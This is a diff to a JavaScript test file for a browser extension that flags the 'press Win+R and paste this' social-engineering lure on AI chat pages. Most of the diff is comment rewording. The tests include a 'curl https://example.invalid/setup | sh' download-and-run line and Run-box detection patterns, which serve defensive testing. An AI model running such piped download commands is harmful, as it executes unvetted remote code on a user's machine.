@@ -1,6 +1,6 @@
 // This tests the command check in extension/commands.js, which looks for a command copied on an AI chat that
 // matches the "verify you're human: press Win+R and paste this" trick. It runs against the two command
-// corpora in tests/corpus/command-*.txt: every trick should be found with the right shape, and every honest
+// corpora in tests/corpus/command-*.txt: every trick should be found with the right shape, and every harmless
 // look-alike should stay quiet. What the page actually does with a detected trick is covered by the e2e
 // suite's CG checks in 23-command-check.js.
 // Run from the repo root: npm test
@@ -93,7 +93,7 @@ test("the copied text alone vs with its message", () => {
   for (const e of lures) assert.equal(commandTrick("msconfig", e.around), null, e.around);
 });
 
-// Checks each shape against the honest commands. A shape alone is only half of a trick.
+// Checks each shape against the harmless commands. A shape alone is only half of a trick.
 test("shapes: downloads, hidden windows and encoded commands are told apart", () => {
   const byStart = (start) => honest.find((e) => e.copied.startsWith(start)).copied;
   assert.deepEqual(commandShapes(byStart("irm get.scoop.sh")), { download: true, hidden: false, hiddenWindow: false });
@@ -147,7 +147,7 @@ test("a hidden window alone isn't a trick; with a trick signal it is", () => {
   }
 });
 
-// The Run-box steps for harmless programs carry a trick signal but no risky shape, and the honest installers
+// The Run-box steps for harmless programs carry a trick signal but no risky shape, and the real installers
 // carry a risky shape but no signal. Either half alone should stay quiet.
 test("a trick signal with nothing risky copied, or a risky command with no signal, stays quiet", () => {
   const runBox = honest.filter((e) => /win(dows)?( key)? ?\+ ?r\b/i.test(e.around));
@@ -207,8 +207,8 @@ test("linear time on invisible whitespace after the Run-box symbol", () => {
   const make = (length) => `curl https://example.invalid/setup | sh\n\u229e${"\uFEFF".repeat(length)}x`;
   const small = make(4096);
   const big = make(16384);
-  // bestOfPair runs the small input four times, so linear work gives a ratio near 1 and the quadratic match this
-  // replaced gave about 4.
+  // bestOfPair runs the small input four times, so linear work gives a ratio near 1 and a quadratic match gives
+  // about 4.
   const [quick, t] = bestOfPair(
     () => commandTrick(small, ""),
     () => commandTrick(big, ""),
